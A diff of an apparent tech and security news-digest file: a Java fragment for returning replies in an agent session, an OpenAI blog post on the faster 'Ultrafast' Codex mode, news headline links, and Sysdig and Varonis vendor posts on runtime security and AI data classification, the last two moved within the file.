Duration.between(Instant.now(), replyCutoff).toMillis()); String answer = remaining == 0 ? null : replies.poll(remaining, TimeUnit.MILLISECONDS); if (Instant.now().isAfter(replyCutoff)) answer = null; if (active.get() && !expired.get()) returnResult(sessionId, call, answer); } catch (InterruptedException ignored) { Thread.currentThread().interrupt(); } catch (Exception error) { if (active.get() && !expired.get()) { replyError.set(new IllegalStateException("Could not return the reply", error)); closeStream(); } } } private void returnResult(String sessionId, AgentFunctionCallItem call, String answer) throws Exception { var result = answer == null || answer.isBlank() ? Map.of("status", "no_answer") : Map.of("status", "answered", "answer", answer); client .beta() .agents() .sessions() .events() .create( EventCreateParams.builder() .sessionId(sessionId) .addEvent( AgentSessionInputParam.AgentSessionInputToolResult.builder() .turnId(call.turnId()) .callId(call.callId()) .success(true) .output(new JsonMapper().writeValueAsString(result)) .build()) .build()); } private String retrieveAnswer(String sessionId, String turnId) { var items = client .beta() .agents() .sessions() .turns() .items() .list( ItemListParams.builder() .sessionId(sessionId) .turnId(turnId) .order(ItemListParams.Order.DESC) .build()); for (var item : items.autoPager()) { if (item.message().isEmpty()) continue; var message = item.message().get(); if (message.role().toString().equals("assistant") && message.status().toString().equals("completed") && message.phase().map(phase -> phase.toString().equals("final_answer")).orElse(false)) { return message.content().stream() .flatMap(part -> part.outputText().stream()) .map(part -> part.text()) .collect(Collectors.joining("\n")); } } throw new IllegalStateException("The completed turn has no final answer"); } private void deliver(String text) { if (delivered.compareAndSet(false, true)) System.out.println(text); } private void closeStream() { var stream = streamRef.getAndSet(null); if (stream != null) stream.close(); } private void startInputReader() { var input = new Thread( () -> { try { var reader = new BufferedReader(new InputStreamReader(System.in)); String line; while ((line = reader.readLine()) != null) replies.add(line.trim()); } catch (java.io.IOException error) { System.err.println("Input closed: " + error.getMessage()); } }); input.setDaemon(true); input.start(); } }
+
+### [How I stay in the flow with Ultrafast](https://developers.openai.com/blog/how-i-stay-in-the-flow-with-ultrafast)
+2026-11-20 · OpenAI Blog
+
+> Earlier this week, we launched GPT-6
+
+I kind of miss tweaking CSS in DevTools. Trying different colors, font sizes, or animation curves until things felt right. I didn’t necessarily know what I wanted when I started. I was figuring it out as I went. I was in the zone.
+
+These days I fire off a lot of tasks to Codex and walk away from my computer. But especially when building a new UI, I often want to iterate towards a solution instead. Ultrafast has given me a lot of that DevTools feeling back.
+
+Earlier this week, we launched GPT-6.2 Astra and Sol with Ultrafast, offering up to 4.5× faster token generation in Codex. Sol Ultrafast is now available on the $200 Pro plan, and we’re running an API promotion at 3× Standard pricing instead of 6×.
+
+At this point, I can’t imagine working without it. So here are a couple of ways I’ve found Ultrafast to be magical beyond moments where every minute counts, like debugging an incident, and when the extra speed might be less useful.
+
+Getting in the zone
+
+For UI work, I’ll usually start with a rough direction and get something on screen as quickly as possible.
+
+If I don’t know what I want the whole experience to look like, waiting for a long task and burning a bunch of extra tokens on higher reasoning can actually be counterproductive. I’m basically hoping to hit the jackpot and have the model build exactly what I had in mind, even though I haven’t fully figured that out myself. I’d rather sit there, try a few things, see the changes, and give feedback as I go. I can react to what Codex is building instead of trying to proactively dictate every detail up front. And because the individual changes often only take a couple of seconds, I can stay in the zone.
+
+There’s a couple of things I’ve learned that make Ultrafast feel even more magical:
+
+Use a dev server with hot module reloading. I want to see changes as soon as Codex makes them instead of waiting for a full build.
+
+Keep the site open in the in-app browser. Having the preview next to the chat lets me see changes while I’m prompting.
+
+Give short, individual tasks. I’ll often send one small piece of feedback at a time and jump between different parts of the site as I notice things.
+
+Use annotations. It’s much easier to point at the exact thing I want to change than to describe where it is.
+
+Try dictation or voice mode. I can quickly queue up several small tasks and let Codex work through them while I keep looking at the result.
+
+Start with Light/Low reasoning. Most of these instructions are fairly easy. For something more nuanced, like designing an animation, I might switch to High and then go back to Low.
+
+Keep verification out of the quick iteration loop when it’s unnecessary. For small visual edits, I tell Codex to focus on the code changes while I check the result in the browser. Once I’m happy, I ask it to write the relevant tests and run the additional checks.
+
+Bonus tip: If you have a Codex Micro, using it to trigger dictation with Ultrafast is a great way to quickly queue up a bunch of feedback as you scroll through a page to review it. Alternatively, set up a keyboard shortcut for dictation so you can do the same thing.
+
+Using Ultrafast for documents and computer use
+
+I use the same approach for slides and documents. Rather than asking Codex to design a full deck, I’ll often go one slide at a time, give feedback, see the changes, and iterate from there. With documents, I’ll give feedback on individual passages as I’m reading and work through the edits that way.
+
+More generally, I’ve found it really useful for tasks that rely mostly on the intelligence of the model and don’t need a lot of additional validation between changes. That could be tweaking slides, editing documents, filling out spreadsheets, or even some computer use tasks where the individual actions are quick.
+
+When Ultrafast is less useful
+
+Faster token generation doesn’t mean the entire task finishes 4.5× faster. If most of a turn is spent waiting for a build, test suite, compiler, or other tool call, the overall speedup will be smaller. The compiler still takes as long as it takes.
+
+I asked GPT-6.2 Sol at Medium reasoning to make an Android workout timer keep the screen awake while it was running. Each bar shows the average of three runs, including the one-line edit, an incremental build, and all 18 tests.
+
+Image generation is another good example. If I’m asking Codex to generate an image as part of a task, I might spend most of the time waiting for the image to be generated. Ultrafast can speed up the steps around it, but it won’t make the image itself generate faster.
+
+For a well-defined task that needs a lot of experimentation and validation from the model, the extra speed might also be less valuable. Especially if I’m comfortable walking away and letting Codex run it overnight.
+
+Where I’d try it in the API
+
+The same principle applies to the API: look at how much time someone spends waiting for the model versus waiting for tools.
+
+A couple of use cases where Ultrafast can be helpful:
+
+Document summaries and Q&A. If a document is already in context, the model can generate a summary or answer a follow-up without a lot of additional tool calls.
+
+Fast tool calls and computer use. Form filling is an interesting example. If your app supports a code mode, the model could write a script to fill several fields instead of going back and forth for every action.
+
+Voice experiences. I’d try Ultrafast as a backend model alongside GPT-Live-1 when a quick turnaround matters.
+
+If you already have an API workflow, try setting service_tier to ultrafast and measure the time to the result.
+
+For GPT-6.2 Astra and Sol, the promotional rate is 3× Standard through February 28, 2027, instead of the usual 6× starting March 1.
+
+Staying in the flow
+
+For me, the biggest change is that I can get back into the zone when I’m working towards something I haven’t fully figured out yet. Whether I’m designing a UI, tweaking a slide, or editing a document, I can try things, see what feels right, and keep going without losing my train of thought. That’s the feeling I used to get experimenting in DevTools, and it’s been really fun getting it back with Codex. If you’re trying Ultrafast, start with Light or Low reasoning, keep your feedback loops short, and see where you end up.
 
 ### [Google will launch Android app verification requirement globally in January 2027](https://arstechnica.com/gadgets/2026/11/google-will-launch-android-app-verification-requirement-globally-in-january-2027/)
 2026-11-19 · Ars Technica Security
@@ -137843,14 +136325,14 @@ More than two-thirds (68%) of UK IT security executives claimed to feel caught b
 
 “The principles that make up the foundation of a good security program for securing human identities – just-in-time provisioning, least privilege, good credential hygiene and authentication – have to be applied to our new AI colleagues as well."
 
+### [REG - NCC Group PLC - Notice of Full Year Results](https://news.google.com/rss/articles/CBMivgFBVV95cUxNY3VwYTFKMW91RFV2MDZzNXYtdmlZZUZZeUN0TlhLdnJhUk5jM24xWDc1V045MzlyX1N1SDRBWWxIdDUxQ1hrWXJTSVRhWF91azRSTl9DcXFDeXBjNEFUUTNITHk2aUVDZnFEb2FCak0zMmhjUnBjTnhLdDNweTdLRzhOdlctTlZ1eFRpN1lqUlh6NWZEcUJ3ZU1IWi1EOXJ4YVE2b0JMeU1NcDFING8xcU1sWjlHaVgxOXRZZlBn?oc=5)
+2026-11-19 · Google News: NCC Group · NCC Group
+
 ### [SonicWall urges customers to replace Gen 6 firewalls now](https://news.google.com/rss/articles/CBMilAFBVV95cUxOTGJBeUxSc2Q0OWV6LUZtdVJpckFFNEZLMGRLUWhEMjJuMDNwUmhiQkdSaEVVSVR1c3JwSVl5eGdYV0lLc0NWci1rUUVsSmFad0Q5WGtZQWNDQWN1VE9MRjUxWV9RV1RDRGtraFBoQk8wUDdETjBVTGxSTVNqSk5CWWFISUd3VEVmV3pKNFJablVEd2JW?oc=5)
 2026-11-19 · Google News: SonicWall · SonicWall
 
 ### [Recent outages call for businesses to return to fundamentals: Cybersecurity expert](https://news.google.com/rss/articles/CBMi0wFBVV95cUxQRGlhank4WGdCdmNYeERUcVRadlNDMUJQdDZ2VGJIS2NsUVVaVk5BVjRTMV9MYVVuNEpCcVVZU05RaXMxQUk1VUtVU2FKWURFWGcxLTFuUEtZZ2NZRURaWHNzUWpJdVJOa3Q4STAxMGRkM2xBa0dXZTAyZ1A1YklDWTRuLWNrR3ZvNDZtMHJGcm15VzJoeU9qS3I2VmI2N1pPbmdLZ2JsbDU0UEM3WFFyalhVZmpjbnVueC1CYWpGMnpwUnVST3hIb0JJLTRhMWxFZWk00gHYAUFVX3lxTE5WaEM2Vy1BbG1yYUxPWTlZLVVYeVB2TjR4V3EtTWw5S2g4RUs3eGROdEZNeHM5VG5CaUZ3M2hkaEtsU0tWLTFORnBjWlJkX2JZTzdud2lnWDdvQzBOREtlMGV2ZFJkTThMNGlIb3E5R2VZZnpsX0dUVllLd1B3TU1DZ3VCa3RCN1ZnX2ZEQkZrUGRiR3ZTT2RRbGM5N3lMNzhvNzg0ZTJUMklLdFdPQjFoNlQ1bTE1Yi1BT3JGa0FpZU9sSENyTGNOOG54c1NTdk8xZHh2RWI5bw?oc=5)
 2026-11-19 · Google News: SonicWall · SonicWall
-
-### [How OpenAI’s Performance Factory keeps ChatGPT fast](https://openai.com/index/how-openai-performance-factory-keeps-chatgpt-fast)
-2026-11-19 · OpenAI Blog
 
 ### [Josh Salmanson Named Accenture Federal Services Cyber Practice Lead](https://news.google.com/rss/articles/CBMingFBVV95cUxOYWxGN3RHa3BpOUZwSFlCVWQ5WUlJNk43alJEVzNEclRGVUd0blJvNGFuUHFkdkVCZDV1OTRIMy0zLV9vTlAtdVYwY3ctRlMtbTVHWTRZZmNWRzRDWm8yU2RxNG0yNTJLTktmdXlHMUh3YUdhQ2VCVHVRWkZ6UTJOZFBPamlockFKYTdERlZXRjRwQXg2NTVROG5ocTROZw?oc=5)
 2026-11-19 · Google News: Accenture · Accenture
@@ -137858,14 +136340,14 @@ More than two-thirds (68%) of UK IT security executives claimed to feel caught b
 ### [PwC invests 100M+ to train 85,000 employees for AI](https://news.google.com/rss/articles/CBMiiAFBVV95cUxNRXhoUS16N1FHWjdSdUd3N1hLdzgtS0hPWEZSSEpBc1Fqb0xRbW5FN3cxTFMybmUzZXF5WUtfa0p1bWhvQm9ieVI2QkhhbWQ0Mkx5N0JZcnNiU19Gb2NacWdPTWxpZERjNWVBbmZSSFF1a0IxX0xpQTJuV1RmVDJKZ0JvTjVfN0U0?oc=5)
 2026-11-19 · Google News: PwC · PwC
 
-### [BorderCrossings with EY TP and tax professionals – Nov 2026 | EY - US](https://news.google.com/rss/articles/CBMiqAFBVV95cUxObWxRS2dBX1ZCM25IQ3l1TGJvWE1YaWtacUp4SHVqZ0VwX0xldGZMZGI4Rld1NW9tVmlCX3l3MlpNLU1YTXdTM3dKaEtZVHRpekl3V1oxTjk1NWtwY0J0aGgtVl8xaGF5LW51SjR0bnFFdnlaRFZTU1h1SUM3emZjMzNuV1hqM2tXNEViNFVBOC1kcFlsc0pJZ2RWUUlWV2hfRUwwTU9nZnE?oc=5)
-2026-11-19 · Google News: EY · EY
-
 ### [AI readiness assessment: governance and controls for scale](https://news.google.com/rss/articles/CBMiqwFBVV95cUxNMk5OQnlVZlhYbVozTzRRVEtVN19PQkUwVlVwYzdLRXJIZEFuTXNyZG44Q3d3SWpHNGcyOUVldm1GRmljUS10dlpGZGNNZk1SekoyN3N5MVUtT0l6c3p2clFyLXplQklxdDhGdGNhMm9MOXlrSlVhV3I1cVZaNEROYVhoQmZXa1BHUjFVTk9qS0ptcmxaRVkzcjBwdWJNWWVMSEh2NDBmZkFPMHM?oc=5)
 2026-11-19 · Google News: EY · EY
 
 ### [Craig Chambliss of Neurelis recognized as Entrepreneur Of The Year® 2026 National Overall Award Winner](https://news.google.com/rss/articles/CBMi2wFBVV95cUxNVUdxRWdPOVNfQXJuY3Vpa0xvZEtsbTVDai14akZMQV85cGZKamxsRFJCUXhCT3lBdm8xdEdqTG91aDJUS08zUEhJQ2YwZ3pWenZ2eG1iaG9NWUlfZU8tRkhiZkk0eHdvNElUazBpaGItdG5OM0JyTkNuN0VudklRd1hYSGhleG1OTDcySm1lNjF3dUNYMm82Vm5ZbVhBZTE5MnlSRjNTOFRzZ3pmamc3MEo1WFdQSVh2eWRXc2haa2hLWkFyQWlTWXl5UHFacVk3WEMtQnl6bncweEU?oc=5)
 2026-11-19 · Google News: EY · EY
+
+### [How OpenAI’s Performance Factory keeps ChatGPT fast](https://openai.com/index/how-openai-performance-factory-keeps-chatgpt-fast)
+2026-11-19 · OpenAI Blog
 
 ### [Why the Harness Matters: Early Lessons From the Evo Code Scanning Agent Preview](https://snyk.io/blog/why-harness-matters-evo-code-scanning-agent/)
 2026-11-19 · Snyk Blog · Snyk
@@ -138977,6 +137459,214 @@ Detecting sleeper agents hiding in AI model neurons – Microsoft Security Blog.
 
 Microsoft Researchers Show AI Agents Can Be Backdoored by Editing Fewer Than 10 Neurons – The Hacke
 
+### [Runtime security for Amazon EKS Auto Mode with Sysdig](https://webflow.sysdig.com/blog/runtime-security-for-amazon-eks-auto-mode)
+2026-11-19 · Falco / Sysdig Blog · Falco / Sysdig
+
+> Runtime security adds an extra layer of defense against exploits that static analysis or vulnerability scanners may miss, such as zero-days
+
+If you use Amazon Elastic Kubernetes Service (Amazon EKS) Auto Mode, you benefit from AWS-managed infrastructure, but you still need runtime security for your workloads. Amazon EKS Auto Mode lets AWS run your Kubernetes cluster infrastructure: compute, networking, storage, load balancing, and node patching. That removes a lot of toil. Because AWS operates the nodes for you in a managed model, nodes are identical, predictable, and immutable, with read-only root filesystems and strict security controls. This post covers what that means for runtime security, and how to deploy and use Sysdig Secure with EKS Auto Mode using Universal eBPF.
+
+What changes with Amazon EKS Auto Mode
+
+With standard EKS, AWS manages the control plane, and you manage the worker nodes. Auto Mode extends AWS's responsibility to the nodes and the core cluster capabilities:
+
+Nodes are AWS-managed appliances: a locked-down, container-focused OS (Bottlerocket-based) with a read-only root filesystem and SELinux enforcement. Nodes are replaced regularly, so they never drift. See the Auto Mode documentation for the full list of managed components.
+
+Shared responsibility still applies
+
+AWS managesYou manage
+
+AWS's security guidance for Auto Mode and best practices cover the AWS side. This post covers the last row: what happens inside your workloads at runtime.
+
+Why Auto Mode needs a different agent approach
+
+Auto Mode nodes don't allow kernel module loading for security reasons. Because Bottlerocket fully supports eBPF (Extended Berkeley Packet Filter), Sysdig uses eBPF as the primary mechanism for runtime security. A Universal eBPF driver embedded in the Sysdig Host Shield (agent) enables a real-time approach to monitoring system activity safely within the kernel using system calls as a source of truth.
+
+Learn more about kernel-level security monitoring.
+
+How to get started
+
+Sysdig deploys as a Kubernetes workload, so it follows Auto Mode nodes as AWS adds and replaces them. Nothing runs on the host outside Kubernetes.
+
+Where Sysdig complements AWS-native controls
+
+Amazon GuardDuty, AWS Security Hub, EKS control-plane logging, network policies, and Pod Security Standards are recommended in an Auto Mode design. They cover the AWS and control-plane layers. Sysdig complements these controls with in-depth cloud workload protection. With Sysdig, security teams can apply runtime policies, investigate process activity, monitor file and workload behavior, and correlate events with Kubernetes context.
+
+Customizable detection rules are built on the industry-leading Falco engine. It allows you to monitor system calls to identify errant or suspicious events at the Linux kernel level. You can use the default threat detection rules in Sysdig Secure or easily customize rules to work with your unique threat model.
+
+The dynamic, short-lived nature of container workloads in a Kubernetes environment means static scanning and other traditional security measures may not detect threats that emerge at runtime. You need runtime security-the ability to monitor behavior in real time to quickly identify and address security issues for workloads running on Amazon EKS Auto Mode. For example, a compromised container might spawn an unexpected process or open a network connection that no vulnerability scanner would flag in advance. Runtime monitoring catches that behavior as it happens, with full Kubernetes context such as cluster, namespace, and workload identity.
+
+We recommend proper posture management, including thorough container vulnerability scanning. Runtime security adds an extra layer of defense against exploits that static analysis or vulnerability scanners may miss, such as zero-days. Runtime security matters for modern organizations because it helps protect workloads and data from unauthorized access, malicious or unintentional changes, and suspicious behavior that could indicate an attack.
+
+Try Amazon EKS Auto Mode with Sysdig
+
+The fastest proof of value is a small EKS Auto Mode cluster with Sysdig on Universal eBPF. Check that core detections and Kubernetes context work, then test the response and investigation workflows that matter to your team. Ready to get started? You can request a demo, check out the installation docs, or read more about Sysdig for Kubernetes here: Runtime-Driven Security for Containers & Kubernetes — A Practitioner’s Toolkit.
+
+‍
+
+Co-written with Merin Eralil, ISV Security Partner Solutions Architect – AWS.
+
+### [AI Classification: Turning Insights into Data Security Outcomes](https://www.varonis.com/blog/ai-classification-for-complete-data-security)
+2026-11-19 · Varonis Blog · Varonis
+
+> Knowing where your data lives across cloud, SaaS, on-prem file stores, databases, and AI systems, and what sensitive content it contains is the critical first step to securing...
+
+AI classification: the foundation of AI and data security
+
+Data discovery and classification are foundational to data and AI security. Knowing where your data lives across cloud, SaaS, on-prem file stores, databases, and AI systems, and what sensitive content it contains is the critical first step to securing sensitive data and AI.
+
+The next step is turning data classifications into security outcomes. To do this, security teams need to connect their classifications back to how that data is used, who can access it, and potential exposure. This insight enables teams to analyze and prioritize risk, detect threats, and automate remediation effectively.
+
+Let’s explore more about AI data classification and how Varonis uses AI to understand data in context, enrich findings with critical signals, and drive security outcomes.
+
+How to make AI classification accurate
+
+Before AI-powered data classification can drive security outcomes, it must first be correct. Accuracy isn’t a single feature, but instead the product of reading data completely, in real time, and understanding it in a greater operational context.
+
+Let’s review the three C’s of accurate AI classification:
+
+1. Complete
+
+Analyzing a sample of a data set or only a portion of an environment creates blind spots. Those blind spots skew every downstream decision, from risk scoring to exposure remediation.
+
+That is why Varonis takes a comprehensive approach to classification, scanning every file within the configured classification scope rather than limiting discovery to a subset of files. By scanning at greater depth and volume, Varonis reduces blind spots and builds a more complete view of sensitive data across the environment.
+
+Completeness also extends across content types. Varonis classification spans structured, unstructured, and semi-structured data, while AI Classification adds deeper understanding of unstructured and semi-structured content. This includes formats such as documents, PDFs, presentations, spreadsheets, text files, and logs that can historically create visibility gaps for security teams.
+
+2. Current
+
+Data is never static. It's created, moved, and changed constantly. Having visibility that runs on a schedule means that your view of data is out of date the moment something changes. Having a real-time view of your sensitive data is even more critical when a cyber-attack can move from initial entry to stolen data in as fast as an hour.
+
+Varonis uses true incremental scanning to analyze new or changed content in near real time, so your visibility remains current without rescanning old data. Newly created sensitive data, permission changes, and emerging exposures are reflected quickly enough to trigger an automated remediation policy when you need it. A periodic rescan can’t accomplish this.
+
+3. Contextual
+
+Once you have a complete, current view of all your sensitive data, adding context ensures that classification results are accurate, actionable, and explainable.
+
+Context provided by Varonis AI Classification is two-pronged. First, classification results are contextualized with insights unique to your organization to better inform sensitivity labels and explain where results came from with no training required.
+
+Secondly, the classification results also inform other security efforts, such as access control, activity monitoring, and automated remediation. We’ll explore in greater detail later how context drives both the explainability of classification results and security operations.
+
+The 4 dimensions of AI data classification
+
+Varonis classifies your data completely, continuously, and with greater context without manual intervention, even at multi-petabyte scale.
+
+Varonis AI Classification includes four components that explain what the data is, why it matters, and who's involved. It's this insight that drives risk prioritization, faster remediation, and automations that don’t break operations. Let’s explore the dimensions.
+
+1. Data Class
+
+Data Class provides the foundation for identifying and categorizing sensitive content into structured types. Varonis:
+
+Identifies sensitive data, including PII, PHI, financial records, credentials, and regulated data.
+
+Pinpoints where sensitive data exists and where it may be at risk.
+
+Identifies exposed secrets such as API keys, tokens, and credentials hidden within unstructured content, where regex-based detection has historically struggled.
+
+Example: A finance team stores a spreadsheet of vendor payment details alongside routine budget files. Data Class identifies the bank account and routing numbers within it as financial data, flagging the file as sensitive even though it lives in a folder with dozens of otherwise low-risk documents.
+
+2. Data Subject
+
+Two files can carry the same sensitivity label and still represent very different levels of risk, depending on whose data it is. By classifying the data subject, Varonis:
+
+Identifies business function, ownership, and operational criticality.
+
+Distinguishes sensitive-but-low-impact from sensitive-and-business-critical.
+
+Includes higher-confidence person-name entity detection, sharpening precision for privacy, compliance, and investigation use cases.
+
+Example: An insider leaving the company downloads files. Data subject adds context specifying that the sensitive files are customer contracts and product roadmap data.
+
+3. Data Topic
+
+A keyword can't tell you what a document is actually about. Treating every instance of a term or pattern as equally sensitive creates noise instead of insight. With Data Topics, Varonis:
+
+Defines subject matter and intent, including whether it pertains to M&A, payroll, source code, customer contracts, and other domain-specific themes.
+
+Learns language and topics unique to each customer's own environment, without manual tuning.
+
+Can flag a file as sensitive from meaning alone — no keyword or format match required.
+
+Calibrates sensitivity to each organization's own industry, geography, and business activity.
+
+Example: The word "sodium" could relate to fertilizer ingredients or a medical patient record. Without evaluating surrounding content, there's no way to know which — and if it's the latter, that implicates PHI/HIPAA and SSNs.
+
+4. Classification Enrichment
+
+As we’ve discussed, data classifications without greater context limit results to insights rather than delivering outcomes. Grounding your sensitive data in its relationship to your business and security operations enables more actionable intelligence and answers the question, “Why should I care about this right now?”
+
+By enriching classifications, Varonis:
+
+Augments findings with access, activity, and risk signals.
+
+Correlates sensitivity to exposure level, usage patterns, and policy violations.
+
+Continuously updates enrichments as data, access, and usage evolve.
+
+Example: Two files are classified as sensitive Business and IP data related to a pending acquisition. Both contain the same information and receive the same classification result. Classification enrichment reveals that one file is locked down to a small legal team, while the other is accessible to hundreds of employees via inherited group permissions and has been downloaded multiple times recently. The classification is identical, but the risk is not.
+
+How Varonis is different
+
+Subject, Topic, Class, and Context signals often live across fragmented, asset-first views, making it hard to answer questions like "Where does GDPR regulated data live across my whole estate?" without piecing together multiple reports.
+
+Varonis' Data Classification Inventory combines all four components — Subject, Topic, Class, and Classification Enrichment — into one data-centric view of what data is, why it matters, who can access it, and how it's used. Teams can start with why the data matters or data class, then drill straight into the affected assets.
+
+Where data discovery or DSPM tools often stop at a label, Varonis uses classification to drive threat detection, exposure analysis, and automated remediation across the entire data estate.
+
+Making AI data classification explainable
+
+Using AI to classify data is only useful if you can trust it, and trust requires explainability and the ability to verify results.
+
+Many tools can use AI to read and classify content but don’t offer a way to verify its accuracy or the reasoning behind it. If you can't understand why data was classified a certain way, you can't confidently act on it. Explainability turns AI-powered data classification from a black box into intelligence that can be verified, trusted, and operationalized across governance, threat detection, and remediation workflows.
+
+Varonis provides transparent, human-readable reasoning behind every AI classification, so you know exactly where it came from. This includes:
+
+What was detected: Patterns, entities, topics, with specific text highlighted and underlined in context.
+
+How it was determined: AI inference, deterministic match, or both, with human-readable descriptions explaining the rationale.
+
+Why it matters: Exposure, access, business criticality.
+
+Every result is auditable for compliance, defensible under scrutiny, and verifiable.
+
+Going back to the sodium example: without explainability, a user may see a classification result on the term "sodium" but have no way to determine whether it relates to agricultural fertilizer data or a patient’s medical record. Varonis surfaces the exact source text and surrounding context that drove the result, allowing users to quickly validate whether the classification is tied to a healthcare record or another use of the term entirely.
+
+Varonis believes in building a classification engine that is accurate from the start, which is why we invest in extraction and OCR quality, ensuring that even inconsistent or hard-to-parse files are read reliably.
+
+How to turn data classification into security outcomes
+
+Once you’ve established a complete, current, and contextualized AI Classification engine that you can trust, the final piece is turning that visibility into outcomes. For most solutions, classification is the endpoint. For Varonis, it's the starting point.
+
+Varonis turns classification into outcomes by integrating classification intelligence directly into:
+
+Risk prioritization: Sensitivity + exposure + activity = determines real risk.
+
+Automated remediation: Fix overexposed data, revoke unnecessary access, and enforce least privilege, with enough historical context to verify it won’t break a business process.
+
+Threat detection: Behavioral analytics on classified data surfaces real threats.
+
+Governance workflows: Policy enforcement, access reviews, retention management.
+
+Let’s see what that looks like in practice. A due diligence file for an unannounced acquisition sits in a shared drive. Varonis AI Classification identifies it as sensitive Business and IP data based on its content. Varonis flags it as overexposed to an organization-wide group. Later on, it detects a user account accessing the file from a location it has never logged in from before. Because Varonis correlates all these signals together, the activity is immediately prioritized as high risk. This enables investigation and response through either automation, guided remediation, or Varonis MDDR.
+
+It might take three separate tools to identify sensitive data, discover that it's overexposed, and monitor for access from an unusual geolocation. Varonis does all three, correlates the intelligence together, and takes automated action to reduce risk. Without all these ingredients woven together, you're getting fragments of intelligence, not the bigger picture and actionable risk reduction.
+
+Data residency and privacy
+
+Varonis provides full transparency into its AI classification models while preserving data residency.
+
+When AI analysis is needed to understand a file's meaning, only a sample of its content is sent to the Varonis cloud environment. That sample is encrypted in transit and processed solely to generate a classification result. That sample is not stored, and once a file has been classified, it isn't reprocessed on future scans. Customer data is never used to train Varonis AI models.
+
+In cases where organizations have regulatory constraints that require their data to remain within their perimeter, Varonis offers local deployment, with models run in the customer's environment. Rather than treating customer content as training material, Varonis uses it to generate classifications, metadata, and security insights that remain under the customer's control.
+
+This architecture offers both a fast time-to-value for the default managed model and an option for privacy-sensitive use cases.
+
+Varonis AI Classification: using context to drive outcomes
+
+Accurately discovering and understanding sensitive data is important. It’s the foundation. But reading data well was never the hard part. The catalyst in turning classification intelligence into security outcomes is context: knowing who has access, whether data is overexposed, why the data matters to the business, and whether action can be taken automatically and safely. With context and explainability, data classification can deliver real outcomes: a reduced blast radius and threat prevention. Varonis AI Classification is best-of-breed and goes beyond intelligence to deliver accurate, explainable, and actionable results at scale.
+
+That’s the outcome Varonis AI Classification is built to deliver.
+
 ### [See PR scans in action](https://openai.com/business/learn/pr-scans-demo)
 2026-11-19 · OpenAI Blog
 
@@ -139253,214 +137943,6 @@ Language and accent also leave the level of formality open. In Hindi, a courteou
 The examples distinguish a casual “yes, tell me” from a more courteous equivalent. That gives the model a clearer target than simply asking it to sound professional. Use phrases a local support representative would actually say, and test them in context rather than translating an English script word for word.
 
 For more on pronunciation cues, personality, greetings, and interruption behavior, see the GPT-Live prompting guide. The voice agent evaluation guide covers how to turn your listening cases into a repeatable evaluation as you change voices, prompts, or models.
-
-### [Runtime security for Amazon EKS Auto Mode with Sysdig](https://webflow.sysdig.com/blog/runtime-security-for-amazon-eks-auto-mode)
-2026-11-19 · Falco / Sysdig Blog · Falco / Sysdig
-
-> Runtime security adds an extra layer of defense against exploits that static analysis or vulnerability scanners may miss, such as zero-days
-
-If you use Amazon Elastic Kubernetes Service (Amazon EKS) Auto Mode, you benefit from AWS-managed infrastructure, but you still need runtime security for your workloads. Amazon EKS Auto Mode lets AWS run your Kubernetes cluster infrastructure: compute, networking, storage, load balancing, and node patching. That removes a lot of toil. Because AWS operates the nodes for you in a managed model, nodes are identical, predictable, and immutable, with read-only root filesystems and strict security controls. This post covers what that means for runtime security, and how to deploy and use Sysdig Secure with EKS Auto Mode using Universal eBPF.
-
-What changes with Amazon EKS Auto Mode
-
-With standard EKS, AWS manages the control plane, and you manage the worker nodes. Auto Mode extends AWS's responsibility to the nodes and the core cluster capabilities:
-
-Nodes are AWS-managed appliances: a locked-down, container-focused OS (Bottlerocket-based) with a read-only root filesystem and SELinux enforcement. Nodes are replaced regularly, so they never drift. See the Auto Mode documentation for the full list of managed components.
-
-Shared responsibility still applies
-
-AWS managesYou manage
-
-AWS's security guidance for Auto Mode and best practices cover the AWS side. This post covers the last row: what happens inside your workloads at runtime.
-
-Why Auto Mode needs a different agent approach
-
-Auto Mode nodes don't allow kernel module loading for security reasons. Because Bottlerocket fully supports eBPF (Extended Berkeley Packet Filter), Sysdig uses eBPF as the primary mechanism for runtime security. A Universal eBPF driver embedded in the Sysdig Host Shield (agent) enables a real-time approach to monitoring system activity safely within the kernel using system calls as a source of truth.
-
-Learn more about kernel-level security monitoring.
-
-How to get started
-
-Sysdig deploys as a Kubernetes workload, so it follows Auto Mode nodes as AWS adds and replaces them. Nothing runs on the host outside Kubernetes.
-
-Where Sysdig complements AWS-native controls
-
-Amazon GuardDuty, AWS Security Hub, EKS control-plane logging, network policies, and Pod Security Standards are recommended in an Auto Mode design. They cover the AWS and control-plane layers. Sysdig complements these controls with in-depth cloud workload protection. With Sysdig, security teams can apply runtime policies, investigate process activity, monitor file and workload behavior, and correlate events with Kubernetes context.
-
-Customizable detection rules are built on the industry-leading Falco engine. It allows you to monitor system calls to identify errant or suspicious events at the Linux kernel level. You can use the default threat detection rules in Sysdig Secure or easily customize rules to work with your unique threat model.
-
-The dynamic, short-lived nature of container workloads in a Kubernetes environment means static scanning and other traditional security measures may not detect threats that emerge at runtime. You need runtime security-the ability to monitor behavior in real time to quickly identify and address security issues for workloads running on Amazon EKS Auto Mode. For example, a compromised container might spawn an unexpected process or open a network connection that no vulnerability scanner would flag in advance. Runtime monitoring catches that behavior as it happens, with full Kubernetes context such as cluster, namespace, and workload identity.
-
-We recommend proper posture management, including thorough container vulnerability scanning. Runtime security adds an extra layer of defense against exploits that static analysis or vulnerability scanners may miss, such as zero-days. Runtime security matters for modern organizations because it helps protect workloads and data from unauthorized access, malicious or unintentional changes, and suspicious behavior that could indicate an attack.
-
-Try Amazon EKS Auto Mode with Sysdig
-
-The fastest proof of value is a small EKS Auto Mode cluster with Sysdig on Universal eBPF. Check that core detections and Kubernetes context work, then test the response and investigation workflows that matter to your team. Ready to get started? You can request a demo, check out the installation docs, or read more about Sysdig for Kubernetes here: Runtime-Driven Security for Containers & Kubernetes — A Practitioner’s Toolkit.
-
-‍
-
-Co-written with Merin Eralil, ISV Security Partner Solutions Architect – AWS.
-
-### [AI Classification: Turning Insights into Data Security Outcomes](https://www.varonis.com/blog/ai-classification-for-complete-data-security)
-2026-11-19 · Varonis Blog · Varonis
-
-> Knowing where your data lives across cloud, SaaS, on-prem file stores, databases, and AI systems, and what sensitive content it contains is the critical first step to securing...
-
-AI classification: the foundation of AI and data security
-
-Data discovery and classification are foundational to data and AI security. Knowing where your data lives across cloud, SaaS, on-prem file stores, databases, and AI systems, and what sensitive content it contains is the critical first step to securing sensitive data and AI.
-
-The next step is turning data classifications into security outcomes. To do this, security teams need to connect their classifications back to how that data is used, who can access it, and potential exposure. This insight enables teams to analyze and prioritize risk, detect threats, and automate remediation effectively.
-
-Let’s explore more about AI data classification and how Varonis uses AI to understand data in context, enrich findings with critical signals, and drive security outcomes.
